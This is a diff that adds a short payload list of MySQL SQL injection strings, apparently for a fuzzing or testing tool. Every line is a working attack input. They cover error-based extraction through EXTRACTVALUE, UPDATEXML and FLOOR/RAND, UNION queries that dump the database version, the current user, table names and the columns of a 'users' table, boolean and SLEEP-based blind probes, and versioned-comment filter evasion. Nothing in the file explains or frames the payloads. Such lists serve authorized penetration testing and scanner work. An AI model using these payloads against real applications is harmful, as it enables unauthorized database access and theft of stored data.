@@ -1,0 +1,13 @@
+# SQL Injection - MySQL specific
+' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database())))--
+' AND UPDATEXML(1,CONCAT(0x7e,(SELECT version())),1)--
+' UNION SELECT @@version,NULL,NULL--
+' UNION SELECT user(),NULL,NULL--
+' UNION SELECT database(),NULL,NULL--
+' UNION SELECT group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema=database()--
+' UNION SELECT group_concat(column_name),NULL FROM information_schema.columns WHERE table_name='users'--
+' AND 1=1-- -
+' AND SLEEP(3)-- -
+/*!UNION*/ SELECT NULL,NULL--
+/*!50000 UNION*/ SELECT NULL,NULL--
